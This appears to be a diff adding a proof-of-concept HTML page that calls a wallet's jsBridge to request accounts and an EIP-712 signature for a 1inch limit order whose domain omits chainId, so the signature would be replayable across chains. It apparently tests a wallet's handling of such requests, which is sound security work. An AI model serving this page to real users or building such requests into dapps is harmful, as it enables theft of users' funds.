@@ -1,0 +1,45 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>poc25 no chainId domain</title></head>
+<body>
+<h3>poc25 — eth_signTypedData_v4 with a domain that has no chainId</h3>
+<pre id="log"></pre>
+<script>
+const log = (m) => { document.getElementById("log").textContent += m + "\n"; };
+const A = "0xB849E24167c39F2e78c632E556ad5A7323721ff8";
+const USDC = "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48";
+const WETH = "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2";
+let id = 2600;
+function evm(method, params) {
+  const myId = ++id;
+  jsBridge.postEvmMessage(JSON.stringify({ id: myId, method: method, params: params }));
+  log(method + " id=" + myId);
+}
+// EIP-712 domain WITHOUT chainId -> signature valid on every chain that has the same contract
+const typed = {
+  types: {
+    EIP712Domain: [
+      { name: "name", type: "string" },
+      { name: "version", type: "string" },
+      { name: "verifyingContract", type: "address" },
+    ],
+    Order: [
+      { name: "salt", type: "uint256" },
+      { name: "maker", type: "address" },
+      { name: "makerAsset", type: "address" },
+      { name: "takerAsset", type: "address" },
+      { name: "makingAmount", type: "uint256" },
+      { name: "takingAmount", type: "uint256" },
+    ],
+  },
+  primaryType: "Order",
+  domain: { name: "1inch Limit Order Protocol", version: "4", verifyingContract: "0x1111111254EEB25477B68fb85Ed929f73A960582" },
+  message: { salt: "1", maker: A, makerAsset: USDC, takerAsset: WETH, makingAmount: "100000000", takingAmount: "1000000000000000000" },
+};
+(async () => {
+  log("origin=" + location.origin + " bridge=" + typeof window.jsBridge);
+  evm("eth_requestAccounts", []);
+  await new Promise(r => setTimeout(r, 1500));
+  evm("eth_signTypedData_v4", [A, JSON.stringify(typed)]);
+})();
+</script>
+</body></html>
